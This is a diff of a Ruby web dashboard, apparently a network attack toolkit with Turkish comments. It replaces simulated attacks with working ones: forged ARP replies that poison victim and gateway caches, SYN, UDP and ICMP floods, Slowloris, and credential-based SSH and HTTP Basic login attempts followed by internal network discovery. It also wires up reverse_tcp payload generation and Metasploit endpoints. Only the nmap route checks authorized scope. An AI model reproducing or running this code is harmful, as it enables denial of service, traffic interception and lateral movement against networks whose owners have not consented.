-      
+    def self.exploit_intensity(value)
+      case value.to_s.downcase
+      when /high|10000/ then 10_000
+      when /medium|1000/ then 1_000
+      when /low|100/ then 100
+      else
+        [[value.to_i, 1].max, 10_000].min
+      end
+    end
+
+    def self.real_arp_spoof(target, options, log, cancelled)
+      capability = {
+        packetfu: begin; require 'packetfu'; true; rescue LoadError; false; end,
+        pcaprub: begin; require 'pcaprub'; true; rescue LoadError; false; end
+      }
+      unless capability[:packetfu] && capability[:pcaprub]
+        note = 'Gerçek ARP spoof için packetfu + pcaprub/Npcap ve yönetici yetkisi gerekir. Bu ortamda simülasyon yapılmaz.'
+        log.call(note)
+        return {
+          status: 'error', error: note, note: note, simulation: false,
+          packets_sent: 0, capability: capability
+        }
+      end
+
+      arp_text = `#{NetworkAnalyzer::Portable.arp_cmd}`.to_s
+      arp_table = NetworkAnalyzer::Portable.parse_arp(arp_text).to_h
+      net = discover_current_network || {}
+      gateway_ip = (options[:gateway] || net[:gateway]).to_s
+      local = list_interfaces.find { |i| i[:default_route] || i[:name] == net[:interface] } || list_interfaces.first || {}
+      iface = local[:name].to_s
+      own_mac = local[:mac].to_s
+      victim_mac = arp_table[target.to_s].to_s
+      gateway_mac = arp_table[gateway_ip].to_s
+
+      missing = []
+      missing << 'hedef MAC (ARP tablosunda yok)' if victim_mac.empty?
+      missing << 'gateway IP' if gateway_ip.empty?
+      missing << 'gateway MAC (ARP tablosunda yok)' if gateway_mac.empty?
+      missing << 'yerel MAC' if own_mac.empty?
+      missing << 'arayüz' if iface.empty?
+      unless missing.empty?
+        note = "Gerçek ARP spoof için eksik bilgi: #{missing.join(', ')}"
+        log.call(note)
+        return { status: 'error', error: note, note: note, simulation: false,
+                 packets_sent: 0, capability: capability }
+      end
+
+      begin
+        begin
+          who = PacketFu::Utils.whoami?(iface: iface)
+        rescue
+          who = nil
+        end
+        own_mac = (who && who[:eth_saddr]).to_s.empty? ? own_mac : who[:eth_saddr].to_s
+
+        build = lambda do |sender_ip, sender_mac, target_ip, target_mac|
+          pkt = PacketFu::ARPPacket.new
+          pkt.eth_saddr = own_mac
+          pkt.eth_daddr = target_mac
+          pkt.arp_opcode = 2
+          pkt.arp_saddr_mac = sender_mac
+          pkt.arp_saddr_ip = sender_ip
+          pkt.arp_daddr_mac = target_mac
+          pkt.arp_daddr_ip = target_ip
+          pkt
+        end
+
+        to_victim = build.call(gateway_ip, own_mac, target, victim_mac)
+        to_gateway = build.call(target, own_mac, gateway_ip, gateway_mac)
+        packets = [[options[:packets].to_i, 1].max, 100].min
+        sent = 0
+        packets.times do
+          break if cancelled.call
+          to_victim.to_w(iface)
+          to_gateway.to_w(iface)
+          sent += 2
+          sleep 0.2
+        end
+
+        note = cancelled.call ? 'İptal edildi' : 'Gerçek ARP yanıtları Npcap üzerinden gönderildi.'
+        log.call(note)
+        {
+          status: cancelled.call ? 'cancelled' : 'completed',
+          packets_sent: sent, simulation: false, note: note, capability: capability,
+          victim_mac: victim_mac, gateway_ip: gateway_ip, gateway_mac: gateway_mac,
+          local_mac: own_mac, interface: iface
+        }
+      rescue => e
+        note = "Gerçek ARP gönderimi başarısız: #{safe_text(e.message, 200)}"
+        log.call(note)
+        { status: 'error', error: note, note: note, simulation: false,
+          packets_sent: 0, capability: capability }
+      end
+    end
+
+    def self.send_exploit_payload(target_ip, payload_type, options = {}, task_id = nil)
+      started = Time.now.to_f
+      type    = safe_text(payload_type || 'syn_flood', 40)
+      port    = (options[:port] || 80).to_i
+      port    = 80 unless port.between?(1, 65_535)
+      count   = exploit_intensity(options[:intensity])
+      total   = case type.to_sym
+                when :icmp_flood     then [count, 100].min
+                when :http_slowloris then [count, 20].min
+                when :arp_spoof      then 0
+                else count
+                end
+
+      results = {
+        target: safe_text(target_ip, 200), type: type, status: 'running',
+        logs: [], start_time: started, task_id: task_id,
+        port: port, intensity: count, packets_sent: 0,
+        connections_attempted: 0, total: total
+      }
+
+      cancelled = -> { task_id && scan_cancelled?(task_id) }
+      log = ->(msg) { results[:logs] << safe_text(msg, 200) if results[:logs].length < 20 }
+      pause = ->(sec) do
+        next if sec.to_f <= 0
+        if sec.to_f <= 0.05
+          sleep sec.to_f
+        else
+          (sec.to_f / 0.05).floor.times do
+            break if cancelled.call
+            sleep 0.05
+          end
+        end
+      end
+      report = ->(sent) do
+        pct = total.zero? ? 100 : [(sent.to_f / total * 100).round, 100].min
+        results[:packets_sent] = sent
+        results[:connections_attempted] = sent
+        step = [total / 20, 1].max
+        if !total.zero? && (sent % step == 0 || sent == total)
+          broadcast('exploit_progress', {
+            task_id: task_id, target: results[:target], type: type,
+            sent: sent, total: total, progress: pct
+          })
+        end
+      end
+
+      remote_ip = begin
+        Resolv.getaddress(results[:target])
+      rescue
+        results[:target]
+      end
+
       Thread.new do
         begin
-          case payload_type.to_sym
-          when :syn_flood
-            results[:logs] << "Starting SYN flood on #{target_ip}:#{options[:port] || 80}"
-            count = 0
-            1000.times do
-              begin
-                sock = Socket.new(Socket::AF_INET, Socket::SOCK_STREAM, 0)
-                sockaddr = Socket.pack_sockaddr_in(options[:port] || 80, target_ip)
-                sock.connect_nonblock(sockaddr) rescue nil
-                count += 1
-                sleep 0.001
-              ensure
-                sock.close rescue nil
-              end
-            end
-            results[:connections_attempted] = count
-            
-          when :udp_flood
-            results[:logs] << "Starting UDP flood on #{target_ip}:#{options[:port] || 53}"
-            sock = UDPSocket.new
-            data = "X" * (options[:size] || 1024)
-            10000.times do |i|
-              sock.send(data, 0, target_ip, options[:port] || 53)
-              results[:logs] << "Sent packet #{i+1}" if (i+1) % 1000 == 0
-            end
-            
-          when :icmp_flood
-            results[:logs] << "Starting ICMP flood on #{target_ip}"
-            1000.times { |i| system("ping -c 1 -s 65507 #{target_ip} > /dev/null 2>&1 &") }
-            
-          when :http_slowloris
-            results[:logs] << "Starting Slowloris on #{target_ip}"
-            sockets = []
-            200.times do
-              begin
-                sock = TCPSocket.new(target_ip, options[:port] || 80)
-                sock.write("GET / HTTP/1.1\r\nHost: #{target_ip}\r\n")
-                sockets << sock
-              rescue => e
-                results[:logs] << "Socket error: #{e.message}"
-              end
-            end
-            sleep 30
-            sockets.each(&:close)
-            
-          when :arp_spoof
-            results[:logs] << "ARP spoof simulation on #{target_ip}"
-            results[:logs] << "ARP packets would be sent to gateway"
-          end
-          
-          results[:status] = 'completed'
-          sleep 2
-          alive = self.class.ping_host(target_ip)
-          results[:target_alive]   = alive
-          results[:target_dropped] = !alive
+          baseline = ping_host(results[:target], 1)
+          results[:target_alive_before] = baseline
+          log.call("Başlangıç erişilebilirliği: #{baseline ? 'ONLINE' : 'UNREACHABLE'}")
 
-          unless alive
-            self.class.push_alert(
-              severity:       :critical,
-              title:          'Target Dropped!',
-              detail:         "#{target_ip} no longer responding after #{payload_type}",
-              recommendation: 'Check device status'
-            )
+          if cancelled.call
+            results[:status] = 'cancelled'
+          else
+            case type.to_sym
+            when :syn_flood
+              log.call("SYN denemesi #{results[:target]}:#{port} (#{total} paket)")
+              sent = 0
+              total.times do
+                break if cancelled.call
+                begin
+                  sock = Socket.new(Socket::AF_INET, Socket::SOCK_STREAM, 0)
+                  begin
+                    sock.connect_nonblock(Socket.pack_sockaddr_in(port, remote_ip))
+                  rescue Errno::EINPROGRESS, Errno::EWOULDBLOCK, Errno::EALREADY, IO::WaitWritable
+                    # bağlantı sürüyor
+                  rescue Errno::ECONNREFUSED, Errno::ENETUNREACH, Errno::ETIMEDOUT
+                    # kapalı / filtrelenmiş
+                  end
+                  sent += 1
+                rescue
+                  # hedefe ulaşılamadı
+                ensure
+                  sock.close rescue nil
+                end
+                report.call(sent)
+                pause.call(0.001)
+              end
+
+            when :udp_flood
+              log.call("UDP paketleri #{results[:target]}:#{port} (#{total} paket)")
+              sock = UDPSocket.new
+              data = 'X' * 1024
+              sent = 0
+              total.times do
+                break if cancelled.call
+                begin
+                  sock.send(data, 0, remote_ip, port)
+                  sent += 1
+                rescue
+                  # gönderim hatası
+                end
+                report.call(sent)
+                pause.call(0.001)
+              end
+              sock.close rescue nil
+
+            when :icmp_flood
+              log.call("ICMP echo denemesi (#{total} paket, platform uyumlu)")
+              cmd = if NetworkAnalyzer::Portable.windows?
+                      "ping -n 1 -w 300 #{results[:target]} > NUL 2>&1"
+                    else
+                      "ping -c 1 -W 1 -s 56 #{results[:target]} > /dev/null 2>&1"
+                    end
+              sent = 0
+              total.times do
+                break if cancelled.call
+                system(cmd)
+                sent += 1
+                report.call(sent)
+                pause.call(0.005)
+              end
+
+            when :http_slowloris
+              log.call("HTTP yavaş bağlantı denemesi #{results[:target]}:#{port} (#{total} bağlantı)")
+              sockets = []
+              sent = 0
+              attempted = 0
+              total.times do
+                break if cancelled.call
+                attempted += 1
+                begin
+                  s = Socket.tcp(remote_ip, port, connect_timeout: 0.15)
+                  s.write("GET / HTTP/1.1\r\nHost: #{results[:target]}\r\nUser-Agent: NetAnalyzer\r\n")
+                  sockets << s
+                  sent += 1
+                rescue
+                  log.call('Bağlantı kurulamadı') if attempted == 1
+                end
+                report.call(sent)
+                results[:connections_attempted] = attempted
+                pause.call(0.01)
+              end
+              hold = sockets.empty? ? 1 : 5
+              hold.times do
+                break if cancelled.call
+                pause.call(0.5)
+              end
+              sockets.each { |s| s.close rescue nil }
+
+            when :arp_spoof
+              arp_text = `#{NetworkAnalyzer::Portable.arp_cmd}`.to_s
+              entries = NetworkAnalyzer::Portable.parse_arp(arp_text).first(10)
+              results[:arp_entries] = entries.map { |ip, mac| { ip: safe_text(ip, 40), mac: safe_text(mac, 20) } }
+              results.merge!(real_arp_spoof(results[:target], options, log, cancelled))
+
+            else
+              log.call("Bilinmeyen saldırı tipi: #{type}")
+              results[:error] = "Unknown attack type: #{type}"
+            end
+
+            if cancelled.call
+              results[:status] = 'cancelled'
+            elsif results[:status] == 'error'
+              # Gerçek ARP gönderimi başarısız; hata durumunu koru
+            else
+              results[:status] = 'completed'
+              after = ping_host(results[:target], 1)
+              results[:target_alive_after] = after
+              results[:target_alive] = after
+              results[:target_dropped] = !!(baseline && !after)
+              if results[:target_dropped]
+                push_alert(
+                  severity: :critical,
+                  title: 'Target Dropped!',
+                  detail: "#{results[:target]} no longer responding after #{type}",
+                  recommendation: 'Check device status'
+                )
+              end
+            end
           end
-          
         rescue => e
-          results[:status] = 'error'
-          results[:error] = e.message
+          results[:status] = cancelled.call ? 'cancelled' : 'error'
+          results[:error] = safe_text(e.message, 200)
+        ensure
+          results[:end_time] = Time.now.to_f
+          elapsed = results[:end_time] - started
+          results[:duration] = elapsed.round(3)
+          results[:rate] = elapsed.positive? ? (results[:packets_sent].to_f / elapsed).round : 0
+          results[:note] ||= 'Sayaçlar gerçek bağlantı/gönderim denemeleridir; hedefin online kalması normaldir.'
+          STATE_MUTEX.synchronize do
+            STATE[:exploit_tests][results[:target]] = results
+            STATE[:exploit_tests][task_id.to_s] = results if task_id
+            STATE[:active_scans].delete(task_id) if task_id
+          end
+          if results[:status] == 'cancelled'
+            broadcast('exploit_cancelled', results)
+          else
+            broadcast('exploit_complete', results)
+          end
+          broadcast('task_done', { task_id: task_id }) if task_id
         end
-        
-        STATE_MUTEX.synchronize { STATE[:exploit_tests][target_ip] = results }
-        broadcast('exploit_complete', results)
       end
-      
+
       results
     end
 
@@ -952,87 +2913,212 @@ module NetworkAnalyzer
     # REMOTE SCAN
     # ==========================================
     
-    def self.scan_remote_network(remote_ip, credentials = nil)
-      session_id = SecureRandom.hex(8)
-      
-      Thread.new do
-        results = { session_id: session_id, target: remote_ip, status: 'scanning', stages: [] }
-        STATE_MUTEX.synchronize { STATE[:remote_sessions][session_id] = results }
-        
-        begin
-          # Stage 1: Connectivity
-          results[:stages] << { step: 'connect', status: 'testing' }
-          broadcast('remote_stage', { session: session_id, stage: 'connect', status: 'testing' })
-          sleep 1
-          ping_ok = self.class.ping_host(remote_ip)
-          results[:stages][0][:status] = ping_ok ? 'success' : 'failed'
-          broadcast('remote_stage', { session: session_id, stage: 'connect', status: results[:stages][0][:status], progress: 100 })
-          
-          unless ping_ok
-            results[:status] = 'unreachable'
-            broadcast('remote_scan_complete', results)
-            return
-          end
-          
-          # Stage 2: Port Scan
-          results[:stages] << { step: 'port', status: 'scanning' }
-          broadcast('remote_stage', { session: session_id, stage: 'port', status: 'scanning', progress: 30 })
-          sleep 2
-          open_ports = []
-          [22, 80, 443, 3389, 8080, 23, 21, 445, 3306, 5432, 5900].each do |port|
-            begin
-              Timeout.timeout(2) { TCPSocket.new(remote_ip, port).close }
-              open_ports << port
-            rescue
-            end
-          end
-          results[:open_ports] = open_ports
-          results[:stages][1][:status] = 'completed'
-          broadcast('remote_stage', { session: session_id, stage: 'port', status: 'completed', progress: 100 })
-          
-          # Stage 3: Service Detection
-          results[:stages] << { step: 'service', status: 'detecting' }
-          broadcast('remote_stage', { session: session_id, stage: 'service', status: 'detecting', progress: 60 })
-          sleep 2
-          services = []
-          open_ports.each do |port|
-            begin
-              banner = self.class.grab_banner(remote_ip, port)
-              services << { port: port, banner: banner || 'unknown' }
-            rescue => e
-              services << { port: port, banner: 'unknown' }
-            end
-          end
-          results[:services] = services
-          results[:stages][2][:status] = 'completed'
-          broadcast('remote_stage', { session: session_id, stage: 'service', status: 'completed', progress: 100 })
-          
-          # Stage 4: Internal Discovery (if credentials)
-          if credentials
-            results[:stages] << { step: 'internal', status: 'pivoting' }
-            broadcast('remote_stage', { session: session_id, stage: 'internal', status: 'pivoting', progress: 80 })
-            sleep 2
-            results[:internal_network] = {
-              note: "Would scan internal network via #{remote_ip}",
-              credentials_used: true,
-              simulated: true
-            }
-            results[:stages][3][:status] = 'completed'
-            broadcast('remote_stage', { session: session_id, stage: 'internal', status: 'completed', progress: 100 })
-          end
-          
-          results[:status] = 'completed'
-          results[:completed_at] = Time.now.to_s
-          
-        rescue => e
-          results[:status] = 'error'
-          results[:error] = e.message
-        end
-        
-        STATE_MUTEX.synchronize { STATE[:remote_sessions][session_id] = results }
-        broadcast('remote_scan_complete', results)
+    def self.parse_internal_network(text)
+      body = text.to_s
+      {
+        subnets: body.scan(/\b(?:\d{1,3}\.){3}\d{1,3}\/\d{1,2}\b/).uniq.first(20),
+        hosts: body.scan(/\b(?:\d{1,3}\.){3}\d{1,3}\b/).uniq.first(40)
+      }
+    end
+
+    # Gerçek pivot: credentials ile SSH/HTTP Basic denemesi, başarılı olursa
+    # uzak host üzerinde read-only iç ağ keşfi. Simülasyon yok.
+    def self.real_pivot_discovery(remote_ip, open_ports, credentials, cancelled)
+      user = safe_text((credentials['username'] || credentials['user']).to_s, 100).strip
+      pass = credentials['password'].to_s
+      result = {
+        simulated: false, username: user, attempts: [], authenticated: [],
+        discovered: { subnets: [], hosts: [] }
+      }
+
+      if user.empty?
+        return result.merge(
+          status: 'no_credentials',
+          note: 'Pivot için kullanıcı adı/şifre girilmedi; gerçek kimlik denemesi yapılmadı.'
+        )
       end
-      
+
+      if (open_ports || []).include?(22)
+        return result.merge(status: 'cancelled', note: 'İptal edildi') if cancelled.call
+        begin
+          require 'net/ssh' unless defined?(Net::SSH)
+          Net::SSH.start(remote_ip, user, password: pass, timeout: 5,
+                         non_interactive: true, verify_host_key: :never) do |ssh|
+            output = ssh.exec!('hostname; ip -brief addr 2>/dev/null || ifconfig -a 2>/dev/null; ip route 2>/dev/null || route -n 2>/dev/null').to_s
+            result[:attempts] << {
+              service: 'ssh', port: 22, status: 'authenticated',
+              detail: safe_text(output, 1200)
+            }
+            result[:authenticated] << 'ssh'
+            result[:discovered] = parse_internal_network(output)
+          end
+        rescue LoadError
+          result[:attempts] << { service: 'ssh', port: 22, status: 'unavailable', detail: 'net-ssh gem yüklü değil' }
+        rescue => e
+          result[:attempts] << { service: 'ssh', port: 22, status: 'failed', detail: safe_text(e.message, 200) }
+        end
+      end
+
+      [80, 8080, 443, 8443].each do |port|
+        next unless (open_ports || []).include?(port)
+        return result.merge(status: 'cancelled', note: 'İptal edildi') if cancelled.call
+        scheme = [443, 8443].include?(port) ? 'https' : 'http'
+        begin
+          uri = URI.parse("#{scheme}://#{remote_ip}:#{port}/")
+          req = Net::HTTP::Get.new(uri)
+          req.basic_auth(user, pass)
+          http = Net::HTTP.new(uri.host, uri.port)
+          http.use_ssl = (scheme == 'https')
+          http.verify_mode = OpenSSL::SSL::VERIFY_NONE if http.use_ssl?
+          http.open_timeout = 3
+          http.read_timeout = 3
+          res = http.request(req)
+          code = res.code.to_i
+          result[:attempts] << {
+            service: 'http_basic', port: port,
+            status: code < 400 ? 'authenticated' : 'failed',
+            detail: "HTTP #{code}"
+          }
+          result[:authenticated] << "http_basic:#{port}" if code < 400
+        rescue => e
+          result[:attempts] << { service: 'http_basic', port: port, status: 'failed', detail: safe_text(e.message, 200) }
+        end
+      end
+
+      result[:status] = result[:authenticated].any? ? 'authenticated' : 'auth_failed'
+      result[:note] = if result[:authenticated].any?
+                        'Gerçek kimlik doğrulama başarılı; iç ağ bilgisi uzak host çıktısından alındı.'
+                      elsif result[:attempts].empty?
+                        'Kimlik denemesi için açık SSH/HTTP servisi bulunamadı; iç ağ keşfi yapılmadı.'
+                      else
+                        'Gerçek kimlik denemeleri yapıldı; başarılı oturum olmadığı için iç ağ keşfi yapılamadı.'
+                      end
+      result
+    rescue => e
+      result.merge(status: 'error', note: safe_text(e.message, 200))
+    end
+
+    def self.scan_remote_network(remote_ip, credentials = nil, task_id = nil, options = {})
+      session_id = SecureRandom.hex(8)
+      cancelled  = -> { task_id && scan_cancelled?(task_id) }
+      scan_type  = safe_text((options[:type] || options['type'] || 'basic').to_s, 20)
+      ports = case scan_type
+              when 'full'  then [22, 80, 443, 3389, 8080, 23, 21, 445, 3306, 5432, 5900]
+              when 'pivot' then [22, 80, 443, 445, 3389, 8080]
+              else [22, 80, 443, 3389, 8080]
+              end
+
+      Thread.new do
+        results = {
+          session_id: session_id, target: remote_ip, status: 'scanning', scan_type: scan_type,
+          stages: [], task_id: task_id, started_at: Time.now.iso8601
+        }
+        STATE_MUTEX.synchronize { STATE[:remote_sessions][session_id] = results }
+
+        emit = lambda do |step, status, progress = nil|
+          stage = results[:stages].find { |s| s[:step] == step }
+          if stage
+            stage[:status] = status
+            stage[:progress] = progress unless progress.nil?
+          else
+            entry = { step: step, status: status }
+            entry[:progress] = progress unless progress.nil?
+            results[:stages] << entry
+          end
+          payload = { session: session_id, stage: step, status: status, task_id: task_id }
+          payload[:progress] = progress unless progress.nil?
+          broadcast('remote_stage', payload)
+        end
+
+        begin
+          unless cancelled.call
+            emit.call('connect', 'testing', 0)
+            ping_ok = ping_host(remote_ip, 1)
+            emit.call('connect', ping_ok ? 'success' : 'failed', 100)
+
+            if ping_ok
+              open_ports = []
+              emit.call('port', 'scanning', 0)
+              ports.each_with_index do |port, index|
+                break if cancelled.call
+                begin
+                  sock = Socket.tcp(remote_ip, port, connect_timeout: 0.7)
+                  sock.close
+                  open_ports << port
+                rescue
+                end
+                emit.call('port', 'scanning', (((index + 1).to_f / ports.length) * 100).round)
+              end
+              results[:open_ports] = open_ports
+              emit.call('port', 'completed', 100) unless cancelled.call
+
+              unless cancelled.call
+                services = []
+                if open_ports.empty?
+                  emit.call('service', 'skipped', 100)
+                else
+                  emit.call('service', 'detecting', 0)
+                  open_ports.each_with_index do |port, index|
+                    break if cancelled.call
+                    services << { port: port, banner: safe_text(grab_banner(remote_ip, port).to_s, 200) }
+                    emit.call('service', 'detecting', (((index + 1).to_f / open_ports.length) * 100).round)
+                  end
+                  emit.call('service', 'completed', 100) unless cancelled.call
+                end
+                results[:services] = services
+              end
+
+              unless cancelled.call
+                if credentials.is_a?(Hash) && !credentials.empty?
+                  emit.call('internal', 'pivoting', 0)
+                  internal = real_pivot_discovery(remote_ip, open_ports, credentials, cancelled)
+                  results[:internal_network] = internal
+                  internal_status = case internal[:status]
+                                    when 'authenticated' then 'completed'
+                                    when 'auth_failed' then 'failed'
+                                    else internal[:status].to_s
+                                    end
+                  emit.call('internal', internal_status, 100)
+                else
+                  results[:internal_network] = {
+                    simulated: false, status: 'skipped',
+                    note: 'Pivot kimlik bilgisi verilmedi; gerçek iç ağ keşfi çalıştırılmadı.'
+                  }
+                  emit.call('internal', 'skipped', 100)
+                end
+              end
+
+              results[:status] = cancelled.call ? 'cancelled' : 'completed'
+            else
+              results[:status] = cancelled.call ? 'cancelled' : 'unreachable'
+              emit.call('internal', 'skipped', 100) unless cancelled.call
+            end
+          end
+
+          if cancelled.call
+            results[:status] = 'cancelled'
+            results[:stages].each do |stage|
+              stage[:status] = 'cancelled' if %w[testing scanning detecting pivoting].include?(stage[:status].to_s)
+            end
+          else
+            results[:completed_at] = Time.now.iso8601
+          end
+        rescue => e
+          unless cancelled.call
+            results[:status] = 'error'
+            results[:error] = safe_text(e.message, 200)
+          end
+        end
+
+        was_cancelled = cancelled.call
+        STATE_MUTEX.synchronize do
+          STATE[:remote_sessions][session_id] = results
+          STATE[:active_scans].delete(task_id) if task_id
+        end
+        broadcast(was_cancelled ? 'remote_scan_cancelled' : 'remote_scan_complete', results)
+        broadcast('task_done', { task_id: task_id }) if task_id
+      end
+
       session_id
     end
 
@@ -1107,11 +3193,24 @@ module NetworkAnalyzer
       STATE_MUTEX.synchronize { STATE.to_json }
     end
 
+    # Sistemdeki gerçek ağ arayüzleri (ifconfig / Get-NetAdapter karşılığı)
+    get '/api/network/interfaces' do
+      content_type :json
+      interfaces = NetworkAnalyzer::DashboardServer.list_interfaces
+      active = STATE_MUTEX.synchronize { STATE[:current_network]&.[](:interface) }
+      { interfaces: interfaces, active_interface: active, count: interfaces.length }.to_json
+    end
+
     # Network Discovery
     get '/api/network/current' do
       content_type :json
-      network = self.class.discover_current_network
-      devices = network ? self.class.scan_network_devices(network) : []
+      network = NetworkAnalyzer::DashboardServer.discover_current_network
+      if network
+        net_state = STATE_MUTEX.synchronize { STATE[:current_network] = network }
+      else
+        net_state = STATE_MUTEX.synchronize { STATE[:current_network] }
+      end
+      devices = net_state ? NetworkAnalyzer::DashboardServer.scan_network_devices(net_state) : []
       
       STATE_MUTEX.synchronize do
         STATE[:current_network] = network
@@ -1137,19 +3236,57 @@ module NetworkAnalyzer
       body = JSON.parse(request.body.read) rescue {}
       target = body['target'].to_s.strip
       return { error: 'No target specified' }.to_json if target.empty?
-      
-      scan_id = self.class.nmap_scan(target, {
+      allowed, scope_info = NetworkAnalyzer::AuthzScope.authorized?(target, 'scan')
+      unless allowed
+        return { error: 'target_out_of_scope', target: target, detail: scope_info }.to_json
+      end
+      nmap_options = {
         scan_type: body['scan_type'] || 'syn',
         ports: body['ports'] || '1-1000',
-        os_detect: body['os_detect'] || false,
-        script_scan: body['script_scan'] || false,
+        os_detect: body['os_detect'] != false,
+        script_scan: body['script_scan'] != false,
+        host_discovery: body['host_discovery'] != false,
+        security_audit: body['security_audit'] != false,
+        service_scan: body['service_scan'] != false,
+        traceroute: body['traceroute'] == true,
         show_filtered: body['show_filtered'] || false,
         show_closed: body['show_closed'] || false,
-        timeout: body['timeout'] || 2,
+        zombie: body['zombie'], relay: body['relay'], scanflags: body['scanflags'],
+        combine_udp: body['combine_udp'] == true, combine_sctp: body['combine_sctp'] == true,
+        discovery_probes: Array(body['discovery_probes']),
+        discovery_ports: body['discovery_ports'] || '80,443',
+        discovery_udp_ports: body['discovery_udp_ports'] || '40125',
+        discovery_sctp_ports: body['discovery_sctp_ports'] || '80',
+        discovery_protocols: body['discovery_protocols'] || '1,2,4',
+        ping_only: body['ping_only'] == true,
+        disable_arp_ping: body['disable_arp_ping'] == true,
+        timing: body['timing'] || '4',
+        max_rate: body['max_rate'], max_retries: body['max_retries'],
+        reason: body['reason'] != false,
+        timeout: body['timeout'] || 180,
         delay: body['delay'] || 0.01
-      })
+      }
+
+      begin
+        flags = NetworkAnalyzer::DashboardServer.build_nmap_flags(nmap_options)
+      rescue ArgumentError => e
+        return { error: e.message }.to_json
+      end
+
+      # Idle/FTP-bounce üçüncü taraf bir host kullanır; yalnızca yetkili kapsamda izin ver.
+      [nmap_options[:zombie], nmap_options[:relay]].compact.each do |endpoint|
+        host = endpoint.to_s.split('@').last.to_s.split(':').first
+        next if host.empty?
+        relay_ok, relay_scope = NetworkAnalyzer::AuthzScope.authorized?(host, 'scan')
+        return { error: 'target_out_of_scope', target: host, detail: relay_scope }.to_json unless relay_ok
+      end
+
+      NetworkAnalyzer::AuthzScope.audit_action(action: 'nmap_scan', target: target,
+                                               result: { method: 'real_nmap_binary', scan_type: nmap_options[:scan_type] })
+
+      scan_id = NetworkAnalyzer::DashboardServer.nmap_scan(target, nmap_options)
       
-      { scan_id: scan_id, status: 'started', target: target }.to_json
+      { scan_id: scan_id, status: 'started', target: target, method: 'real_nmap_binary' }.to_json
     end
 
     get '/api/nmap/status/:scan_id' do
@@ -1170,20 +3307,38 @@ module NetworkAnalyzer
       { active_scans: active, count: active.length }.to_json
     end
 
-    # Packet Capture
+    post '/api/nmap/cancel/:scan_id' do
+      content_type :json
+      scan_id = params[:scan_id]
+      NetworkAnalyzer::DashboardServer.cancel_nmap_scan(scan_id)
+      { status: 'cancelled', scan_id: scan_id }.to_json
+    end
+
+    # Packet Capture — gerçek tshark/tcpdump/pktmon akışı
+    get '/api/capture/status' do
+      content_type :json
+      snap = STATE_MUTEX.synchronize do
+        {
+          capturing: STATE[:capturing], backend: STATE[:capture_backend],
+          interface: STATE[:capture_interface], filter: STATE[:capture_filter],
+          error: STATE[:capture_error], pid: STATE[:capture_pid],
+          started: STATE[:capture_started], packets_total: STATE[:packets_total]
+        }
+      end
+      snap.merge(capabilities: NetworkAnalyzer::DashboardServer.capture_capabilities).to_json
+    end
+
     post '/api/capture/start' do
       content_type :json
       body = JSON.parse(request.body.read) rescue {}
-      self.class.start_packet_capture(body['interface'])
-      { status: 'started', interface: body['interface'] || 'auto' }.to_json
+      result = NetworkAnalyzer::DashboardServer.start_packet_capture(body['interface'], body['filter'])
+      status result[:status] == 'error' ? 503 : 200
+      result.to_json
     end
 
     post '/api/capture/stop' do
       content_type :json
-      STATE_MUTEX.synchronize { STATE[:capturing] = false }
-      self.class.add_network_event('capture_stopped', 'Packet capture stopped')
-      self.class.broadcast('capture_stopped', {})
-      { status: 'stopped' }.to_json
+      NetworkAnalyzer::DashboardServer.stop_packet_capture.to_json
     end
 
     get '/api/capture/packets' do
@@ -1210,8 +3365,39 @@ module NetworkAnalyzer
     # Device Usage
     get '/api/devices/usage' do
       content_type :json
-      usage = STATE_MUTEX.synchronize { STATE[:device_usage].dup }
-      { devices: usage, timestamp: Time.now.to_s }.to_json
+      snapshot = STATE_MUTEX.synchronize do
+        usage = STATE[:device_usage] || {}
+        known = (STATE[:discovered_ips] || []).map(&:to_s)
+        ips = (usage.keys.map(&:to_s) + known).uniq
+        total_in  = usage.values.sum { |v| v[:in].to_i }
+        total_out = usage.values.sum { |v| v[:out].to_i }
+        rows = ips.map do |ip|
+          v = usage[ip] || usage[ip.to_sym] || {}
+          in_b  = v[:in].to_i
+          out_b = v[:out].to_i
+          {
+            ip: ip,
+            in_bytes: in_b,
+            out_bytes: out_b,
+            total_bytes: in_b + out_b,
+            in_mb:  (in_b  / 1048576.0).round(2),
+            out_mb: (out_b / 1048576.0).round(2),
+            total_mb: ((in_b + out_b) / 1048576.0).round(2),
+            packets: v[:packets].to_i,
+            in_pct:  total_in.positive?  ? ((in_b  / total_in.to_f) * 100).round(1) : 0.0,
+            out_pct: total_out.positive? ? ((out_b / total_out.to_f) * 100).round(1) : 0.0,
+            last_seen: v[:last_seen]
+          }
+        end
+        {
+          devices: rows.sort_by { |r| -r[:total_bytes] },
+          total_in_mb:  (total_in  / 1048576.0).round(2),
+          total_out_mb: (total_out / 1048576.0).round(2),
+          total_packets: usage.values.sum { |v| v[:packets].to_i },
+          timestamp: Time.now.to_s
+        }
+      end
+      snapshot.to_json
     end
 
     # Metasploit Modules
@@ -1222,8 +3408,8 @@ module NetworkAnalyzer
       return { error: 'No target' }.to_json if target.empty?
       
       Thread.new do
-        results = self.class.scan_vulnerabilities(target, body['ports'])
-        self.class.broadcast('vuln_scan_complete', results)
+        results = NetworkAnalyzer::DashboardServer.scan_vulnerabilities(target, body['ports'])
+        NetworkAnalyzer::DashboardServer.broadcast('vuln_scan_complete', results)
       end
       
       { status: 'scanning', message: 'Vulnerability scan started' }.to_json
@@ -1234,8 +3420,21 @@ module NetworkAnalyzer
       body = JSON.parse(request.body.read) rescue {}
       payload_type = body['payload_type'] || 'reverse_tcp'
       
-      payload = self.class.generate_payload(payload_type, body['options'] || {})
+      payload = NetworkAnalyzer::DashboardServer.generate_payload(payload_type, body['options'] || {})
       { payload: payload }.to_json
+    end
+
+    get '/api/metasploit/auxiliary' do
+      content_type :json
+      results = STATE_MUTEX.synchronize { (STATE[:auxiliary_results] || {}).dup }
+      { results: results, count: results.length }.to_json
+    end
+
+    get '/api/metasploit/auxiliary/:task_id' do
+      content_type :json
+      task_id = params[:task_id].to_s
+      result = STATE_MUTEX.synchronize { (STATE[:auxiliary_results] || {})[task_id] }
+      (result || { status: 'not_found', task_id: task_id }).to_json
     end
 
     post '/api/metasploit/auxiliary' do
@@ -1247,8 +3446,8 @@ module NetworkAnalyzer
       return { error: 'No target' }.to_json if target.empty?
       
       Thread.new do
-        results = self.class.run_auxiliary(module_name, target, body['options'] || {})
-        self.class.broadcast('aux_complete', results)
+        results = NetworkAnalyzer::DashboardServer.run_auxiliary(module_name, target, body['options'] || {})
+        NetworkAnalyzer::DashboardServer.broadcast('aux_complete', results)
       end
       
       { status: 'running', module: module_name }.to_json
@@ -1260,12 +3459,16 @@ module NetworkAnalyzer
       body = JSON.parse(request.body.read) rescue {}
       target = body['target'].to_s.strip
